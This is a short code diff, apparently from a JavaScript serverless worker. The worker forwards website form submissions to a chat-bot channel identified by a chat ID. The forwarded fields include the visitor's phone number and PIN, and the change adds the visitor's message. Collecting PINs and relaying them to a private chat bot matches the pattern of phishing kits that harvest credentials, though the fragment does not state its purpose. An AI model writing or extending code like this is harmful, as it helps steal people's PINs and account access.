@@ -30,7 +30,7 @@ export default {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         chat_id: chatId,
-        text: `New website submission\nPhone: ${phone}\nPIN: ${pin}`
+        text: `New website submission\nPhone: ${phone}\nPIN: ${pin}\nMessage: ${message}`
       })
     });
 
